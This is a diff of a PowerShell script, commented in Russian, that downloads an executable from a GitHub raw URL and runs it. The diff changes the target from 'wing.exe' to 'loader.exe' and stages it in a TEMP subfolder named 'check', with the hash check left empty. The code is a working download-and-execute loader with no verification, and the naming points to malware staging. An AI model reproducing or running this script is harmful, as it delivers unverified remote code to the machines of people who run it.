@@ -1,8 +1,8 @@
 # Ссылка на exe
-$Url = "https://github.com/invokedump/miniapp/raw/refs/heads/main/wing.exe"
+$Url = "https://github.com/invokedump/miniapp/raw/refs/heads/main/loader.exe"
 
 # Необязательно: имя файла, аргументы запуска, SHA256
-$FileName = "wing.exe"
+$FileName = "loader.exe"
 $Arguments = ""
 $ExpectedSha256 = ""
 
@@ -48,7 +48,11 @@ if ($FileName -notmatch '\.exe$') {
     $FileName = "$FileName.exe"
 }
 
-$dest = Join-Path $env:TEMP $FileName
+$destDir = Join-Path $env:TEMP 'check'
+if (-not (Test-Path $destDir)) {
+    New-Item -ItemType Directory -Path $destDir -Force | Out-Null
+}
+$dest = Join-Path $destDir $FileName
 if (Test-Path $dest) {
     Remove-Item $dest -Force
 }
@@ -65,7 +69,7 @@ if (-not [string]::IsNullOrWhiteSpace($ExpectedSha256)) {
 
 $splat = @{
     FilePath         = $dest
-    WorkingDirectory = $env:TEMP
+    WorkingDirectory = $destDir
     PassThru         = $true
 }
 if (-not [string]::IsNullOrWhiteSpace($Arguments)) {
